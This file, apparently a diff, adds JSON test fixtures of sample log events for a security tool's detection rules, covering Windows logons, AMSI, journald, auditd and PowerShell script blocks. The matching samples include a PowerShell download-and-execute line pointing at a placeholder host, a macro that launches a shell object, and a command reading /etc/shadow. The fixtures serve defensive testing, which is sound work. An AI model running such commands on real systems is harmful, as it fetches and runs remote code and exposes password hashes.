@@ -1,0 +1,376 @@
+[
+  {
+    "name": "windows_event_log",
+    "rules": [
+      "windows_event_log"
+    ],
+    "records": [
+      {
+        "name": "match",
+        "description": "A network logon fails; the logon type is text that reads as 3.",
+        "os": "windows",
+        "kind": 1000,
+        "body": {
+          "channel": "Security",
+          "provider": "Microsoft-Windows-Security-Auditing",
+          "event_id": 4625,
+          "version": 0,
+          "level": 0,
+          "keywords": 9227875636482146304,
+          "record_id": 77,
+          "computer": "vector-host",
+          "event_data": [
+            {
+              "name": "TargetUserName",
+              "value": "alice"
+            },
+            {
+              "name": "LogonType",
+              "value": "3"
+            }
+          ]
+        }
+      },
+      {
+        "name": "no_match",
+        "description": "A console logon fails.",
+        "os": "windows",
+        "kind": 1000,
+        "body": {
+          "channel": "Security",
+          "provider": "Microsoft-Windows-Security-Auditing",
+          "event_id": 4625,
+          "version": 0,
+          "level": 0,
+          "keywords": 9227875636482146304,
+          "record_id": 77,
+          "computer": "vector-host",
+          "event_data": [
+            {
+              "name": "TargetUserName",
+              "value": "alice"
+            },
+            {
+              "name": "LogonType",
+              "value": "2"
+            }
+          ]
+        }
+      }
+    ]
+  },
+  {
+    "name": "amsi",
+    "rules": [
+      "amsi"
+    ],
+    "records": [
+      {
+        "name": "match",
+        "description": "The macro makes a shell object.",
+        "os": "windows",
+        "kind": 1001,
+        "body": {
+          "app_name": "OFFICE_VBA",
+          "app_family": "office_vba",
+          "content_state": "full",
+          "content_text": "CreateObject(\"WScript.Shell\").Run \"calc\"",
+          "original_size": 80,
+          "truncated": false,
+          "content_sha256": {
+            "$hex": "1111111111111111111111111111111111111111111111111111111111111111"
+          },
+          "stored_sha256": {
+            "$hex": "1111111111111111111111111111111111111111111111111111111111111111"
+          },
+          "provider_dropped": 0,
+          "process_id": 4242,
+          "session": 9,
+          "process_start_time": 1767225600000000000
+        }
+      },
+      {
+        "name": "no_match",
+        "description": "The content was not stored, so there is no text to match.",
+        "os": "windows",
+        "kind": 1001,
+        "body": {
+          "app_name": "OFFICE_VBA",
+          "app_family": "office_vba",
+          "content_state": "omitted",
+          "original_size": 90,
+          "truncated": false,
+          "content_sha256": {
+            "$hex": "1111111111111111111111111111111111111111111111111111111111111111"
+          },
+          "provider_dropped": 0
+        }
+      }
+    ]
+  },
+  {
+    "name": "journald",
+    "rules": [
+      "journald"
+    ],
+    "records": [
+      {
+        "name": "match",
+        "description": "The password is wrong.",
+        "os": "linux",
+        "kind": 1100,
+        "body": {
+          "fields": [
+            {
+              "name": "SYSLOG_IDENTIFIER",
+              "value": "sshd-session"
+            },
+            {
+              "name": "MESSAGE",
+              "value": "Failed password for root from 203.0.113.5 port 50022 ssh2"
+            }
+          ]
+        }
+      },
+      {
+        "name": "match_bytes",
+        "description": "The message is a byte string that is not UTF-8.",
+        "os": "linux",
+        "kind": 1100,
+        "body": {
+          "fields": [
+            {
+              "name": "SYSLOG_IDENTIFIER",
+              "value": "sshd"
+            },
+            {
+              "name": "MESSAGE",
+              "value": {
+                "$hex": "4661696c65642070617373776f726420666f7220fffe2066726f6d203230332e302e3131332e35"
+              }
+            }
+          ]
+        }
+      },
+      {
+        "name": "no_match",
+        "description": "The password is accepted.",
+        "os": "linux",
+        "kind": 1100,
+        "body": {
+          "fields": [
+            {
+              "name": "SYSLOG_IDENTIFIER",
+              "value": "sshd"
+            },
+            {
+              "name": "MESSAGE",
+              "value": "Accepted password for root from 203.0.113.5 port 50022 ssh2"
+            }
+          ]
+        }
+      }
+    ]
+  },
+  {
+    "name": "auditd",
+    "rules": [
+      "auditd"
+    ],
+    "records": [
+      {
+        "name": "match",
+        "description": "The event's second audit record is the command.",
+        "os": "linux",
+        "kind": 1101,
+        "body": {
+          "serial": 1234,
+          "records": [
+            {
+              "type": "SYSCALL",
+              "fields": [
+                {
+                  "name": "syscall",
+                  "value": "59"
+                },
+                {
+                  "name": "exe",
+                  "value": "/usr/bin/cat"
+                }
+              ]
+            },
+            {
+              "type": "EXECVE",
+              "fields": [
+                {
+                  "name": "argc",
+                  "value": "2"
+                },
+                {
+                  "name": "a0",
+                  "value": "cat"
+                },
+                {
+                  "name": "a1",
+                  "value": "/etc/shadow"
+                }
+              ]
+            }
+          ]
+        }
+      },
+      {
+        "name": "no_match",
+        "description": "The command reads another file.",
+        "os": "linux",
+        "kind": 1101,
+        "body": {
+          "serial": 1234,
+          "records": [
+            {
+              "type": "SYSCALL",
+              "fields": [
+                {
+                  "name": "syscall",
+                  "value": "59"
+                },
+                {
+                  "name": "exe",
+                  "value": "/usr/bin/cat"
+                }
+              ]
+            },
+            {
+              "type": "EXECVE",
+              "fields": [
+                {
+                  "name": "argc",
+                  "value": "2"
+                },
+                {
+                  "name": "a0",
+                  "value": "cat"
+                },
+                {
+                  "name": "a1",
+                  "value": "/etc/hostname"
+                }
+              ]
+            }
+          ]
+        }
+      }
+    ]
+  },
+  {
+    "name": "ps_script",
+    "rules": [
+      "ps_script_event_log",
+      "ps_script_amsi"
+    ],
+    "records": [
+      {
+        "name": "event_log_match",
+        "description": "The script block log has the script.",
+        "os": "windows",
+        "kind": 1000,
+        "body": {
+          "channel": "Microsoft-Windows-PowerShell/Operational",
+          "provider": "Microsoft-Windows-PowerShell",
+          "event_id": 4104,
+          "version": 0,
+          "level": 5,
+          "keywords": 0,
+          "record_id": 77,
+          "computer": "vector-host",
+          "event_data": [
+            {
+              "name": "MessageNumber",
+              "value": "1"
+            },
+            {
+              "name": "MessageTotal",
+              "value": "1"
+            },
+            {
+              "name": "ScriptBlockText",
+              "value": "IEX (New-Object Net.WebClient).DownloadString('https://files.example/a')"
+            }
+          ]
+        }
+      },
+      {
+        "name": "event_log_no_match",
+        "description": "The script block log has a harmless script.",
+        "os": "windows",
+        "kind": 1000,
+        "body": {
+          "channel": "Microsoft-Windows-PowerShell/Operational",
+          "provider": "Microsoft-Windows-PowerShell",
+          "event_id": 4104,
+          "version": 0,
+          "level": 5,
+          "keywords": 0,
+          "record_id": 77,
+          "computer": "vector-host",
+          "event_data": [
+            {
+              "name": "MessageNumber",
+              "value": "1"
+            },
+            {
+              "name": "MessageTotal",
+              "value": "1"
+            },
+            {
+              "name": "ScriptBlockText",
+              "value": "Get-ChildItem C:\\"
+            }
+          ]
+        }
+      },
+      {
+        "name": "amsi_match",
+        "description": "AMSI has the script.",
+        "os": "windows",
+        "kind": 1001,
+        "body": {
+          "app_name": "PowerShell_C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe_10.0.19041.1",
+          "app_family": "powershell",
+          "content_state": "full",
+          "content_text": "IEX (New-Object Net.WebClient).DownloadString('https://files.example/a')",
+          "original_size": 144,
+          "truncated": false,
+          "content_sha256": {
+            "$hex": "1111111111111111111111111111111111111111111111111111111111111111"
+          },
+          "stored_sha256": {
+            "$hex": "1111111111111111111111111111111111111111111111111111111111111111"
+          },
+          "provider_dropped": 0
+        }
+      },
+      {
+        "name": "amsi_no_match",
+        "description": "AMSI has the text from another application.",
+        "os": "windows",
+        "kind": 1001,
+        "body": {
+          "app_name": "OFFICE_VBA",
+          "app_family": "office_vba",
+          "content_state": "full",
+          "content_text": "DownloadString",
+          "original_size": 28,
+          "truncated": false,
+          "content_sha256": {
+            "$hex": "1111111111111111111111111111111111111111111111111111111111111111"
+          },
+          "stored_sha256": {
+            "$hex": "1111111111111111111111111111111111111111111111111111111111111111"
+          },
+          "provider_dropped": 0
+        }
+      }
+    ]
+  }
+]
